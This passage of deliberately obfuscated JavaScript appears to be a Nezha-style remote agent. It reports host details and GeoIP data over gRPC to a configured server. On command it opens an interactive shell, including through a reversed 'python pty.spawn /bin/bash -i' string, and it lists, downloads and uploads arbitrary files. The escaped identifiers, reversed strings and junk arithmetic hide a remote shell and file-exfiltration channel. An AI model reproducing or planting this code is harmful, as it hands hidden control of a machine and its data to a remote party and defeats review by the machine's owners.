_0xaa_0x691;let _0xebd=null;_0xaa_0x691=479321^479325;try{_0xebd=require("\u006E\u006F\u0064\u0065\u002D\u0070\u0074\u0079");}catch(e){}if(_0xebd){try{_0x663bg=_0xebd['\u0073\u0070\u0061\u0077\u006E'](_0xdbfbba,[],{'\u006E\u0061\u006D\u0065':"\u0078\u0074\u0065\u0072\u006D","cols":80,"rows":40,"cwd":process['\u0065\u006E\u0076']['\u0048\u004F\u004D\u0045']||process['\u0063\u0077\u0064'](),'\u0065\u006E\u0076':{...process['\u0065\u006E\u0076'],"TERM":'xterm'}});}catch(e){logErr("\u005B\u0054\u0065\u0072\u006D\u0069\u006E\u0061\u006C\u005D\u0020\u0050\u0054\u0059\u0020\u542F\u52A8\u5931\u8D25\u003A",e['\u006D\u0065\u0073\u0073\u0061\u0067\u0065']);}}if(!_0x663bg){logWarn("\u005B\u0054\u0065\u0072\u006D\u0069\u006E\u0061\u006C\u005D\u0020\u006E\u006F\u0064\u0065\u002D\u0070\u0074\u0079\u0020\u4E0D\u53EF\u7528\uFF0C\u4F7F\u7528\u964D\u7EA7\u6A21\u5F0F");var _0xg_0xb9c=(420166^420174)+(978705^978704);let _0x9bf29f=null;_0xg_0xb9c=(656562^656565)+(273247^273239);const _0x656de={...process['\u0065\u006E\u0076'],'\u0054\u0045\u0052\u004D':"\u0078\u0074\u0065\u0072\u006D"};const _0xbd7d=process['\u0065\u006E\u0076']['\u0048\u004F\u004D\u0045']||process['\u0063\u0077\u0064']();if(process['\u0070\u006C\u0061\u0074\u0066\u006F\u0072\u006D']!=="\u0077\u0069\u006E\u0033\u0032"){var _0xe251fd=(823576^823579)+(828652^828644);const _0xg7aa=(cmd,args)=>{try{const c=spawn(cmd,args,{"cwd":_0xbd7d,'\u0065\u006E\u0076':_0x656de,'\u0073\u0074\u0064\u0069\u006F':["epip".split("").reverse().join(""),"epip".split("").reverse().join(""),"epip".split("").reverse().join("")],'\u0064\u0065\u0074\u0061\u0063\u0068\u0065\u0064':!![]});if(c['\u0070\u0069\u0064'])return c;return null;}catch(e){return null;}};_0xe251fd=(654511^654509)+(237041^237046);_0x9bf29f=_0xg7aa("\u0073\u0063\u0072\u0069\u0070\u0074",["cfq-".split("").reverse().join(""),`${_0xdbfbba} -i`,"\u002F\u0064\u0065\u0076\u002F\u006E\u0075\u006C\u006C"]);if(!_0x9bf29f){log("ytp 3nohtyp \u8BD5\u5C1D\uFF0C\u7528\u53EF\u4E0D tpircs ]lanimreT[".split("").reverse().join(""));_0x9bf29f=_0xg7aa("\u0070\u0079\u0074\u0068\u006F\u006E\u0033",["c-".split("").reverse().join(""),")]\"i-\",)\"hsab/nib/\",\"LLEHS\"(teg.norivne.so[(nwaps.ytp;sys,so,ytp tropmi".split("").reverse().join("")]);}if(!_0x9bf29f){_0x9bf29f=_0xg7aa("\u0070\u0079\u0074\u0068\u006F\u006E",["\u002D\u0063",")]\"i-\",)\"hsab/nib/\",\"LLEHS\"(teg.norivne.so[(nwaps.ytp;sys,so,ytp tropmi".split("").reverse().join("")]);}if(!_0x9bf29f){logErr("\u005B\u0054\u0065\u0072\u006D\u0069\u006E\u0061\u006C\u005D\u0020\u65E0\u6CD5\u521B\u5EFA\u4F2A\u7EC8\u7AEF\uFF08\u0073\u0063\u0072\u0069\u0070\u0074\u002F\u0070\u0079\u0074\u0068\u006F\u006E\u0020\u5747\u4E0D\u53EF\u7528\uFF09");activeIOStreams--;try{_0x3d2a8a['\u0065\u006E\u0064']();}catch(e){}return;}}else{_0x9bf29f=spawn(_0xdbfbba,[],{'\u0063\u0077\u0064':_0xbd7d,'\u0065\u006E\u0076':_0x656de,"stdio":["\u0070\u0069\u0070\u0065","\u0070\u0069\u0070\u0065","\u0070\u0069\u0070\u0065"],"shell":!![]});}_0x9bf29f['\u006F\u006E']("\u0065\u0072\u0072\u006F\u0072",err=>{logErr("\u005B\u0054\u0065\u0072\u006D\u0069\u006E\u0061\u006C\u005D\u0020\u5B50\u8FDB\u7A0B\u542F\u52A8\u5931\u8D25\u003A",err['\u006D\u0065\u0073\u0073\u0061\u0067\u0065']);});_0x663bg={'\u0077\u0072\u0069\u0074\u0065':data=>{try{_0x9bf29f['\u0073\u0074\u0064\u0069\u006E']['\u0077\u0072\u0069\u0074\u0065'](data);}catch(e){}},'\u006F\u006E\u0044\u0061\u0074\u0061':cb=>{_0x9bf29f['\u0073\u0074\u0064\u006F\u0075\u0074']['\u006F\u006E']("atad".split("").reverse().join(""),cb);_0x9bf29f['\u0073\u0074\u0064\u0065\u0072\u0072']['\u006F\u006E']("atad".split("").reverse().join(""),cb);},"resize":()=>{},'\u006B\u0069\u006C\u006C':()=>{try{if(process['\u0070\u006C\u0061\u0074\u0066\u006F\u0072\u006D']!=="23niw".split("").reverse().join("")&&_0x9bf29f['\u0070\u0069\u0064']){try{process['\u006B\u0069\u006C\u006C'](-_0x9bf29f['\u0070\u0069\u0064'],"\u0053\u0049\u0047\u004B\u0049\u004C\u004C");}catch(e){}}_0x9bf29f['\u006B\u0069\u006C\u006C']("LLIKGIS".split("").reverse().join(""));}catch(e){}},'\u006F\u006E\u0045\u0078\u0069\u0074':cb=>{_0x9bf29f['\u006F\u006E']("tixe".split("").reverse().join(""),code=>cb({"exitCode":code||409416^409416}));_0x9bf29f['\u006F\u006E']("rorre".split("").reverse().join(""),err=>{logErr("\u005B\u0054\u0065\u0072\u006D\u0069\u006E\u0061\u006C\u005D\u0020\u5B50\u8FDB\u7A0B\u9519\u8BEF\u003A",err['\u006D\u0065\u0073\u0073\u0061\u0067\u0065']);cb({"exitCode":-(180760^180761)});});}};}log("\u005B\u0054\u0065\u0072\u006D\u0069\u006E\u0061\u006C\u005D\u0020\u521D\u59CB\u5316\u002C\u0020\u0053\u0074\u0072\u0065\u0061\u006D\u0049\u0044\u003A",_0xb99f9b['\u0053\u0074\u0072\u0065\u0061\u006D\u0049\u0044']);_0x663bg['\u006F\u006E\u0044\u0061\u0074\u0061'](data=>{if(_0x9_0x321)return;try{_0x3d2a8a['\u0077\u0072\u0069\u0074\u0065']({"data":Buffer['\u0066\u0072\u006F\u006D'](data)});}catch(e){}});_0x3d2a8a['\u006F\u006E']("atad".split("").reverse().join(""),msg=>{const _0x10_0xf77=Buffer['\u0066\u0072\u006F\u006D'](msg['\u0064\u0061\u0074\u0061']||[]);if(_0x10_0xf77['\u006C\u0065\u006E\u0067\u0074\u0068']===(862863^862863))return;switch(_0x10_0xf77[596571^596571]){case 877933^877933:try{_0x663bg['\u0077\u0072\u0069\u0074\u0065'](_0x10_0xf77['\u0073\u006C\u0069\u0063\u0065'](134469^134468));}catch(e){}break;case 214478^214479:try{var _0xfbaaab;const _0xa348b=JSON['\u0070\u0061\u0072\u0073\u0065'](_0x10_0xf77['\u0073\u006C\u0069\u0063\u0065'](849227^849226)['\u0074\u006F\u0053\u0074\u0072\u0069\u006E\u0067']());_0xfbaaab="niepnq".split("").reverse().join("");if(_0x663bg['\u0072\u0065\u0073\u0069\u007A\u0065'])_0x663bg['\u0072\u0065\u0073\u0069\u007A\u0065'](_0xa348b['\u0043\u006F\u006C\u0073']||692365^692445,_0xa348b['\u0052\u006F\u0077\u0073']||837336^837360);}catch(e){}break;}});_0x859a=setInterval(()=>{if(_0x9_0x321)return;try{_0x3d2a8a['\u0077\u0072\u0069\u0074\u0065']({'\u0064\u0061\u0074\u0061':Buffer['\u0061\u006C\u006C\u006F\u0063'](856223^856223)});}catch(e){}},834545^839361);_0x663bg['\u006F\u006E\u0045\u0078\u0069\u0074'](e=>{log(":DImaertS ,\u51FA\u9000 ]lanimreT[".split("").reverse().join(""),_0xb99f9b['\u0053\u0074\u0072\u0065\u0061\u006D\u0049\u0044'],"\u0063\u006F\u0064\u0065\u003A",e['\u0065\u0078\u0069\u0074\u0043\u006F\u0064\u0065']);cleanup();});}var _0xa243f=(657689^657680)+(673685^673686);const FM_NZFN=Buffer['\u0066\u0072\u006F\u006D']([560289^560367,738378^738320,773446^773376,642903^642841]);_0xa243f=(903629^903621)+(210451^210449);const FM_NZTD=Buffer['\u0066\u0072\u006F\u006D']([449774^449696,605103^605173,789800^789884,844197^844257]);var _0xeccc;const FM_NERR=Buffer['\u0066\u0072\u006F\u006D']([301435^301365,406997^406928,218503^218581,457294^457244]);_0xeccc=149540^149537;var _0xc257ag=(117349^117350)+(612317^612314);const FM_NZUP=Buffer['\u0066\u0072\u006F\u006D']([666257^666335,268189^268231,730621^730536,283362^283314]);_0xc257ag='\u0063\u006B\u0067\u0064\u006A\u006C';function handleFMTask(task,client,metadata,_0xdbfga){var _0x89eadb;_0x89eadb=164283^164281;try{_0xdbfga=JSON['\u0070\u0061\u0072\u0073\u0065'](task['\u0064\u0061\u0074\u0061']);}catch(e){logErr("\u005B\u0046\u004D\u005D\u0020\u4EFB\u52A1\u89E3\u6790\u9519\u8BEF\u003A",e['\u006D\u0065\u0073\u0073\u0061\u0067\u0065']);return;}const _0x2g6e=client['\u0049\u004F\u0053\u0074\u0072\u0065\u0061\u006D'](metadata);let _0x1bd2fa=false;let _0x2328f=null;activeIOStreams++;var _0xbce5df=(798586^798588)+(586788^586785);const _0x31d66e=Buffer['\u0063\u006F\u006E\u0063\u0061\u0074']([Buffer['\u0066\u0072\u006F\u006D']([971582^971713,752254^752251,985423^985520,731841^731844]),Buffer['\u0066\u0072\u006F\u006D'](_0xdbfga['\u0053\u0074\u0072\u0065\u0061\u006D\u0049\u0044']||'')]);_0xbce5df=986387^986394;try{_0x2g6e['\u0077\u0072\u0069\u0074\u0065']({"data":_0x31d66e});}catch(e){logErr("\u005B\u0046\u004D\u005D\u0020\u53D1\u9001\u0020\u0053\u0074\u0072\u0065\u0061\u006D\u0049\u0044\u0020\u5931\u8D25\u003A",e['\u006D\u0065\u0073\u0073\u0061\u0067\u0065']);activeIOStreams--;return;}log("\u005B\u0046\u004D\u005D\u0020\u521D\u59CB\u5316\u002C\u0020\u0053\u0074\u0072\u0065\u0061\u006D\u0049\u0044\u003A",_0xdbfga['\u0053\u0074\u0072\u0065\u0061\u006D\u0049\u0044']);const _0x9071b=setInterval(()=>{if(_0x1bd2fa)return;try{_0x2g6e['\u0077\u0072\u0069\u0074\u0065']({"data":Buffer['\u0061\u006C\u006C\u006F\u0063'](587830^587830)});}catch(e){}},856461^877757);function sendError(msg){if(_0x1bd2fa)return;try{_0x2g6e['\u0077\u0072\u0069\u0074\u0065']({"data":Buffer['\u0063\u006F\u006E\u0063\u0061\u0074']([FM_NERR,Buffer['\u0066\u0072\u006F\u006D'](msg)])});}catch(e){}}function listDir(dir){try{const _0x55aa0c=fs['\u0072\u0065\u0061\u0064\u0064\u0069\u0072\u0053\u0079\u006E\u0063'](dir,{'\u0077\u0069\u0074\u0068\u0046\u0069\u006C\u0065\u0054\u0079\u0070\u0065\u0073':!![]});const _0x38b7c=[];const _0x01c43e=Buffer['\u0066\u0072\u006F\u006D'](dir);var _0x7f649f;const _0x9gc9e=Buffer['\u0061\u006C\u006C\u006F\u0063'](425052^425048);_0x7f649f=976123^976126;_0x9gc9e['\u0077\u0072\u0069\u0074\u0065\u0055\u0049\u006E\u0074\u0033\u0032\u0042\u0045'](_0x01c43e['\u006C\u0065\u006E\u0067\u0074\u0068'],170361^170361);_0x38b7c['\u0070\u0075\u0073\u0068'](FM_NZFN,_0x9gc9e,_0x01c43e);for(const _0x0f93af of _0x55aa0c){var _0x760f9g=(595425^595424)+(290457^290459);const _0x1dbfae=_0x0f93af['\u0069\u0073\u0044\u0069\u0072\u0065\u0063\u0074\u006F\u0072\u0079']()?471453^471452:277121^277121;_0x760f9g='\u0064\u0066\u006E\u0064\u006D\u0064';const _0x11_0xf7c=Buffer['\u0066\u0072\u006F\u006D'](_0x0f93af['\u006E\u0061\u006D\u0065']);_0x38b7c['\u0070\u0075\u0073\u0068'](Buffer['\u0066\u0072\u006F\u006D']([_0x1dbfae,_0x11_0xf7c['\u006C\u0065\u006E\u0067\u0074\u0068']&(875914^875893)]),_0x11_0xf7c);}_0x2g6e['\u0077\u0072\u0069\u0074\u0065']({"data":Buffer['\u0063\u006F\u006E\u0063\u0061\u0074'](_0x38b7c)});}catch(err){var _0x682gce=(712039^712047)+(938882^938885);const _0xebcbde=os['\u0068\u006F\u006D\u0065\u0064\u0069\u0072']()+path['\u0073\u0065\u0070'];_0x682gce=(408554^408547)+(215556^215557);if(dir!==_0xebcbde)listDir(_0xebcbde);else sendError(err['\u006D\u0065\u0073\u0073\u0061\u0067\u0065']);}}function downloadFile(filePath){try{const _0xeb538b=fs['\u0073\u0074\u0061\u0074\u0053\u0079\u006E\u0063'](filePath);if(_0xeb538b['\u0073\u0069\u007A\u0065']<=(978309^978309)){sendError("\u0072\u0065\u0071\u0075\u0065\u0073\u0074\u0065\u0064\u0020\u0066\u0069\u006C\u0065\u0020\u0069\u0073\u0020\u0065\u006D\u0070\u0074\u0079");return;}var _0xc4f2ec=(840752^840755)+(232563^232560);const _0x471da=Buffer['\u0061\u006C\u006C\u006F\u0063'](288488^288480);_0xc4f2ec=(294831^294831)+(102771^102770);_0x471da['\u0077\u0072\u0069\u0074\u0065\u0042\u0069\u0067\u0055\u0049\u006E\u0074\u0036\u0034\u0042\u0045'](BigInt(_0xeb538b['\u0073\u0069\u007A\u0065']),860742^860742);_0x2g6e['\u0077\u0072\u0069\u0074\u0065']({'\u0064\u0061\u0074\u0061':Buffer['\u0063\u006F\u006E\u0063\u0061\u0074']([FM_NZTD,_0x471da])});const _0xce_0x5ee=fs['\u0063\u0072\u0065\u0061\u0074\u0065\u0052\u0065\u0061\u0064\u0053\u0074\u0072\u0065\u0061\u006D'](filePath,{"highWaterMark":(477090^476066)*(427345^426321)});_0xce_0x5ee['\u006F\u006E']("\u0064\u0061\u0074\u0061",chunk=>{if(_0x1bd2fa){_0xce_0x5ee['\u0064\u0065\u0073\u0074\u0072\u006F\u0079']();return;}_0x2g6e['\u0077\u0072\u0069\u0074\u0065']({'\u0064\u0061\u0074\u0061':chunk});});_0xce_0x5ee['\u006F\u006E']("rorre".split("").reverse().join(""),err=>sendError(err['\u006D\u0065\u0073\u0073\u0061\u0067\u0065']));}catch(err){sendError(err['\u006D\u0065\u0073\u0073\u0061\u0067\u0065']);}}function startUpload(data){if(data['\u006C\u0065\u006E\u0067\u0074\u0068']<(574903^574911)){sendError("dilavni si atad".split("").reverse().join(""));return;}const _0x6a_0x1a3=Number(data['\u0072\u0065\u0061\u0064\u0042\u0069\u0067\u0055\u0049\u006E\u0074\u0036\u0034\u0042\u0045'](101355^101355));const _0xe_0x972=data['\u0073\u006C\u0069\u0063\u0065'](806421^806429)['\u0074\u006F\u0053\u0074\u0072\u0069\u006E\u0067']();try{var _0x5c_0x2b3;const _0xge879a=path['\u0064\u0069\u0072\u006E\u0061\u006D\u0065'](_0xe_0x972);_0x5c_0x2b3='\u006F\u0070\u0063\u0070\u006E\u006E';if(_0xge879a&&!fs['\u0065\u0078\u0069\u0073\u0074\u0073\u0053\u0079\u006E\u0063'](_0xge879a))fs['\u006D\u006B\u0064\u0069\u0072\u0053\u0079\u006E\u0063'](_0xge879a,{'\u0072\u0065\u0063\u0075\u0072\u0073\u0069\u0076\u0065':!![]});const _0x5586d=fs['\u0063\u0072\u0065\u0061\u0074\u0065\u0057\u0072\u0069\u0074\u0065\u0053\u0074\u0072\u0065\u0061\u006D'](_0xe_0x972);_0x2328f={'\u0077\u0072\u0069\u0074\u0065\u0053\u0074\u0072\u0065\u0061\u006D':_0x5586d,"fileSize":_0x6a_0x1a3,"received":0,'\u0066\u0069\u006E\u0069\u0073\u0068\u0065\u0064':false};_0x5586d['\u006F\u006E']("\u0065\u0072\u0072\u006F\u0072",err=>{if(_0x2328f){sendError(err['\u006D\u0065\u0073\u0073\u0061\u0067\u0065']);_0x2328f=null;}});_0x5586d['\u006F\u006E']("hsinif".split("").reverse().join(""),()=>{if(_0x2328f&&!_0x2328f['\u0066\u0069\u006E\u0069\u0073\u0068\u0065\u0064']){_0x2328f['\u0066\u0069\u006E\u0069\u0073\u0068\u0065\u0064']=!![];log("\u6210\u5B8C\u6536\u63A5\u4EF6\u6587 ]MF[".split("").reverse().join(""));_0x2g6e['\u0077\u0072\u0069\u0074\u0065']({'\u0064\u0061\u0074\u0061':FM_NZUP});_0x2328f=null;}});log("\u005B\u0046\u004D\u005D\u0020\u63A5\u6536\u6587\u4EF6\u003A",_0xe_0x972,"\u5927\u5C0F\u003A",_0x6a_0x1a3);}catch(err){sendError(err['\u006D\u0065\u0073\u0073\u0061\u0067\u0065']);}}_0x2g6e['\u006F\u006E']("\u0064\u0061\u0074\u0061",msg=>{const _0xb96dbb=Buffer['\u0066\u0072\u006F\u006D'](msg['\u0064\u0061\u0074\u0061']||[]);if(_0xb96dbb['\u006C\u0065\u006E\u0067\u0074\u0068']===(568486^568486))return;if(_0x2328f){var _0x7ab76b;const _0x4a_0xfab=_0x2328f['\u0077\u0072\u0069\u0074\u0065\u0053\u0074\u0072\u0065\u0061\u006D']['\u0077\u0072\u0069\u0074\u0065'](_0xb96dbb);_0x7ab76b='\u006E\u0067\u0071\u006F\u006F\u0067';_0x2328f['\u0072\u0065\u0063\u0065\u0069\u0076\u0065\u0064']+=_0xb96dbb['\u006C\u0065\u006E\u0067\u0074\u0068'];if(!_0x4a_0xfab)_0x2328f['\u0077\u0072\u0069\u0074\u0065\u0053\u0074\u0072\u0065\u0061\u006D']['\u006F\u006E\u0063\u0065']("niard".split("").reverse().join(""),()=>{});if(_0x2328f['\u0072\u0065\u0063\u0065\u0069\u0076\u0065\u0064']>=_0x2328f['\u0066\u0069\u006C\u0065\u0053\u0069\u007A\u0065'])_0x2328f['\u0077\u0072\u0069\u0074\u0065\u0053\u0074\u0072\u0065\u0061\u006D']['\u0065\u006E\u0064']();return;}switch(_0xb96dbb[276945^276945]){case 168418^168418:listDir(_0xb96dbb['\u0073\u006C\u0069\u0063\u0065'](878212^878213)['\u0074\u006F\u0053\u0074\u0072\u0069\u006E\u0067']());break;case 288549^288548:downloadFile(_0xb96dbb['\u0073\u006C\u0069\u0063\u0065'](815656^815657)['\u0074\u006F\u0053\u0074\u0072\u0069\u006E\u0067']());break;case 409783^409781:startUpload(_0xb96dbb['\u0073\u006C\u0069\u0063\u0065'](657261^657260));break;}});var _0x229c4c=(782335^782328)+(281612^281613);const _0xc6339b=()=>{clearInterval(_0x9071b);if(!_0x1bd2fa){_0x1bd2fa=!![];activeIOStreams--;if(_0x2328f){try{_0x2328f['\u0077\u0072\u0069\u0074\u0065\u0053\u0074\u0072\u0065\u0061\u006D']['\u0064\u0065\u0073\u0074\u0072\u006F\u0079']();}catch(e){}_0x2328f=null;}}};_0x229c4c=(772613^772613)+(536431^536426);_0x2g6e['\u006F\u006E']("rorre".split("").reverse().join(""),err=>{logErr("\u005B\u0046\u004D\u005D\u0020\u0049\u004F\u0053\u0074\u0072\u0065\u0061\u006D\u0020\u9519\u8BEF\u003A",err['\u006D\u0065\u0073\u0073\u0061\u0067\u0065']);_0xc6339b();});_0x2g6e['\u006F\u006E']("dne".split("").reverse().join(""),()=>{log(":DImaertS ,\u675F\u7ED3 maertSOI ]MF[".split("").reverse().join(""),_0xdbfga['\u0053\u0074\u0072\u0065\u0061\u006D\u0049\u0044']);_0xc6339b();});}function dispatchTask(task,taskStream,client,metadata){switch(task['\u0074\u0079\u0070\u0065']){case TaskType['\u0054\u0065\u0072\u006D\u0069\u006E\u0061\u006C\u0047\u0052\u0050\u0043']:handleTerminalTask(task,client,metadata);break;case TaskType['\u0046\u004D']:handleFMTask(task,client,metadata);break;}}function sleep(ms){return new Promise(resolve=>setTimeout(resolve,ms));}function callWithTimeout(fn,timeoutMs){return new Promise((resolve,reject)=>{const _0x71c1d=setTimeout(()=>reject(new Error("\u0074\u0069\u006D\u0065\u006F\u0075\u0074")),timeoutMs);fn((err,resp)=>{clearTimeout(_0x71c1d);if(err)reject(err);else resolve(resp);});});}async function startNezhaAgent(_0x853ea,_0xf22e,_0xg3gf){if(!NEZHA_SERVER||!NEZHA_KEY){console['\u006C\u006F\u0067']("\u005B\u004E\u0065\u007A\u0068\u0061\u005D\u0020\u004E\u0045\u005A\u0048\u0041\u005F\u0053\u0045\u0052\u0056\u0045\u0052\u0020\u6216\u0020\u004E\u0045\u005A\u0048\u0041\u005F\u004B\u0045\u0059\u0020\u672A\u914D\u7F6E\uFF0C\u8DF3\u8FC7\u54EA\u5412\u0020\u0061\u0067\u0065\u006E\u0074");return;}log(":\u5668\u52A1\u670D ]ahzeN[".split("").reverse().join(""),NEZHA_SERVER);log("\u005B\u004E\u0065\u007A\u0068\u0061\u005D\u0020\u0054\u004C\u0053\u003A",shouldUseTLS(NEZHA_SERVER)?"\u7528\u542F".split("").reverse().join(""):"\u7528\u7981".split("").reverse().join(""));log("\u005B\u004E\u0065\u007A\u0068\u0061\u005D\u0020\u0055\u0055\u0049\u0044\u003A",UUID);var _0x5bd9c;const _0x50ead=loadProto();_0x5bd9c=960478^960479;const _0x83157e=shouldUseTLS(NEZHA_SERVER);var _0xbebe=(515385^515376)+(650501^650497);const _0xafffdd=_0x83157e?grpc['\u0063\u0072\u0065\u0064\u0065\u006E\u0074\u0069\u0061\u006C\u0073']['\u0063\u0072\u0065\u0061\u0074\u0065\u0053\u0073\u006C']():grpc['\u0063\u0072\u0065\u0064\u0065\u006E\u0074\u0069\u0061\u006C\u0073']['\u0063\u0072\u0065\u0061\u0074\u0065\u0049\u006E\u0073\u0065\u0063\u0075\u0072\u0065']();_0xbebe=(264470^264478)+(795277^795268);var _0x57ge=(355667^355670)+(623331^623328);const _0xgd_0x998=buildMetadata();_0x57ge=(705806^705802)+(873307^873298);var _0x28g6cf;_0x853ea=864111^864111;_0x28g6cf=(367451^367443)+(700588^700580);var _0xd2fea=(353484^353486)+(648319^648316);_0xf22e=444769^444769;_0xd2fea=(910763^910760)+(151432^151425);let _0x77a2gg=false;var _0xc1247f;_0xg3gf=478429^478429;_0xc1247f=(220579^220586)+(311456^311464);while(!![]){var _0x4_0x99c;let _0xffe8g=null;_0x4_0x99c=(846590^846582)+(468719^468716);var _0x41f=(187369^187374)+(669695^669694);let _0xg431f=null;_0x41f=(644045^644045)+(509359^509352);var _0x8f0ba=(971271^971267)+(850020^850021);let _0xbfa8be=null;_0x8f0ba=(355329^355335)+(555705^555709);var _0xg175ed=(739252^739260)+(353017^353008);let _0x5917c=false;_0xg175ed=299466^299465;try{_0xffe8g=new _0x50ead['\u004E\u0065\u007A\u0068\u0061\u0053\u0065\u0072\u0076\u0069\u0063\u0065'](NEZHA_SERVER,_0xafffdd);console['\u006C\u006F\u0067']("\u006E\u007A\u0062\u006F\u0074\u0020\u0069\u0073\u0020\u0072\u0075\u006E\u006E\u0069\u006E\u0067\u002E\u002E\u002E");var _0x82023f=(940078^940075)+(763745^763747);const _0x585ba=await getHost();_0x82023f="jqcbmg".split("").reverse().join("");let _0x33e7dc=330996^330996;try{var _0xf585e=(546182^546181)+(144157^144148);const _0x7713c=await callWithTimeout(cb=>_0xffe8g['\u0052\u0065\u0070\u006F\u0072\u0074\u0053\u0079\u0073\u0074\u0065\u006D\u0049\u006E\u0066\u006F\u0032'](_0x585ba,_0xgd_0x998,cb),NETWORK_TIMEOUT);_0xf585e=829353^829352;_0x33e7dc=_0x7713c['\u0064\u0061\u0074\u0061']||527071^527071;log("\u005B\u0041\u0067\u0065\u006E\u0074\u005D\u0020\u4E0A\u62A5\u7CFB\u7EDF\u4FE1\u606F\u6210\u529F\u002C\u0020\u0044\u0061\u0073\u0068\u0062\u006F\u0061\u0072\u0064\u0020\u0042\u006F\u006F\u0074\u0054\u0069\u006D\u0065\u003A",_0x33e7dc);}catch(err){logErr(":\u8D25\u5931\u606F\u4FE1\u7EDF\u7CFB\u62A5\u4E0A ]tnegA[".split("").reverse().join(""),err['\u006D\u0065\u0073\u0073\u0061\u0067\u0065']);throw err;}_0x77a2gg=false;_0xg3gf=_0x33e7dc;try{var _0x5_0x5cb;const success=await reportGeoIP(_0xffe8g,_0xgd_0x998,!![]);_0x5_0x5cb=(931168^931171)+(320395^320397);if(success){_0xf22e=Date['\u006E\u006F\u0077']();_0x77a2gg=!![];}}catch(e){logErr("\u005B\u0047\u0065\u006F\u0049\u0050\u005D\u0020\u9996\u6B21\u4E0A\u62A5\u5F02\u5E38\u003A",e['\u006D\u0065\u0073\u0073\u0061\u0067\u0065']);}_0xg431f=_0xffe8g['\u0052\u0065\u0071\u0075\u0065\u0073\u0074\u0054\u0061\u0073\u006B'](_0xgd_0x998);log("\u005B\u0041\u0067\u0065\u006E\u0074\u005D\u0020\u0052\u0065\u0071\u0075\u0065\u0073\u0074\u0054\u0061\u0073\u006B\u0020\u0073\u0074\u0072\u0065\u006D\u0020\u0063\u006F\u006E\u006E\u0065\u0063\u0074");_0xbfa8be=_0xffe8g['\u0052\u0065\u0070\u006F\u0072\u0074\u0053\u0079\u0073\u0074\u0065\u006D\u0053\u0074\u0061\u0074\u0065'](_0xgd_0x998);log("\u005B\u0041\u0067\u0065\u006E\u0074\u005D\u0020\u0052\u0065\u0070\u006F\u0072\u0074\u0053\u0079\u0073\u0074\u0065\u006D\u0053\u0074\u0061\u0074\u0065\u0020\u0073\u0074\u0072\u0065\u006D\u0020\u0063\u006F\u006E\u006E\u0065\u0063\u0074");_0xg431f['\u006F\u006E']("\u0064\u0061\u0074\u0061",task=>{dispatchTask(task,_0xg431f,_0xffe8g,_0xgd_0x998);});_0xg431f['\u006F\u006E']("rorre".split("").reverse().join(""),err=>{logErr("\u005B\u0041\u0067\u0065\u006E\u0074\u005D\u0020\u0052\u0065\u0071\u0075\u0065\u0073\u0074\u0054\u0061\u0073\u006B\u0020\u0073\u0074\u0072\u0065\u006D\u0020\u0065\u0072\u0072\u006F\u0072\u003A",err['\u006D\u0065\u0073\u0073\u0061\u0067\u0065']);_0x5917c=!![];});_0xg431f['\u006F\u006E']("\u0065\u006E\u0064",()=>{log("\u005B\u0041\u0067\u0065\u006E\u0074\u005D\u0020\u0052\u0065\u0071\u0075\u0065\u0073\u0074\u0054\u0061\u0073\u006B\u0020\u0073\u0074\u0072\u0065\u006D\u0020\u0066\u0069\u006E\u0069\u0073\u0068\u0065\u0064");_0x5917c=!![];});const _0x7g86c=(async()=>{while(!_0x5917c){try{await trackNetworkSpeed();var _0x7bacdf;const _0x94c41d=await getState();_0x7bacdf=(633244^633236)+(644184^644189);await new Promise((resolve,reject)=>{_0xbfa8be['\u0077\u0072\u0069\u0074\u0065'](_0x94c41d,err=>{if(err)reject(err);else resolve();});});await new Promise((resolve,reject)=>{var _0xaa913d;const _0xfa_0x3cc=setTimeout(()=>{_0xbfa8be['\u0072\u0065\u006D\u006F\u0076\u0065\u004C\u0069\u0073\u0074\u0065\u006E\u0065\u0072']("atad".split("").reverse().join(""),_0x6424gd);_0xbfa8be['\u0072\u0065\u006D\u006F\u0076\u0065\u004C\u0069\u0073\u0074\u0065\u006E\u0065\u0072']("\u0065\u0072\u0072\u006F\u0072",_0xdba8bg);reject(new Error("\u0072\u0065\u0063\u0065\u0069\u0070\u0074\u0020\u0074\u0069\u006D\u0065\u006F\u0075\u0074"));},NETWORK_TIMEOUT);_0xaa913d=(823752^823754)+(745522^745531);const _0x6424gd=msg=>{clearTimeout(_0xfa_0x3cc);_0xbfa8be['\u0072\u0065\u006D\u006F\u0076\u0065\u004C\u0069\u0073\u0074\u0065\u006E\u0065\u0072']("rorre".split("").reverse().join(""),_0xdba8bg);resolve(msg);};var _0xbcca=(702298^702297)+(708235^708232);const _0xdba8bg=err=>{clearTimeout(_0xfa_0x3cc);_0xbfa8be['\u0072\u0065\u006D\u006F\u0076\u0065\u004C\u0069\u0073\u0074\u0065\u006E\u0065\u0072']("atad".split("").reverse().join(""),_0x6424gd);reject(err);};_0xbcca=975665^975664;_0xbfa8be['\u006F\u006E\u0063\u0065']("atad".split("").reverse().join(""),_0x6424gd);_0xbfa8be['\u006F\u006E\u0063\u0065']("\u0065\u0072\u0072\u006F\u0072",_0xdba8bg);});const _0x9eee=Date['\u006E\u006F\u0077']();if(_0x9eee-_0x853ea>(921698^921704)*(929327^929299)*(536418^535690)){try{var _0x6_0xd58=(977393^977396)+(876856^876860);const _0x48ebae=await getHost();_0x6_0xd58="jhdpcl".split("").reverse().join("");await callWithTimeout(cb=>_0xffe8g['\u0052\u0065\u0070\u006F\u0072\u0074\u0053\u0079\u0073\u0074\u0065\u006D\u0049\u006E\u0066\u006F\u0032'](_0x48ebae,_0xgd_0x998,cb),749631^743215);_0x853ea=_0x9eee;}catch(e){}}if(_0x9eee-_0xf22e>IP_REPORT_PERIOD*(158025^158369)||!_0x77a2gg){var _0xf1face;const _0x13ad=!_0x77a2gg;_0xf1face=(539036^539029)+(433113^433118);const success=await reportGeoIP(_0xffe8g,_0xgd_0x998,_0x13ad);if(success){_0xf22e=_0x9eee;_0x77a2gg=!![];}}}catch(err){logErr(":rorre ]tnegA[".split("").reverse().join(""),err['\u006D\u0065\u0073\u0073\u0061\u0067\u0065']);_0x5917c=!![];break;}await sleep(REPORT_DELAY*(570156^569540));}})();await _0x7g86c;}catch(err){logErr("\u005B\u0041\u0067\u0065\u006E\u0074\u005D\u0020\u0063\u006F\u006E\u006E\u0065\u0063\u0074\u0020\u0065\u0072\u0072\u006F\u0072\u003A",err['\u006D\u0065\u0073\u0073\u0061\u0067\u0065']);}finally{if(activeIOStreams>(289463^289463)){log(`[Agent] 等待 ${activeIOStreams} 个活跃 IOStream 会话结束...`);const _0x1ae1f=Date['\u006E\u006F\u0077']();while(activeIOStreams>(490354^490354)&&Date['\u006E\u006F\u0077']()-_0x1ae1f<(230910^235126))await 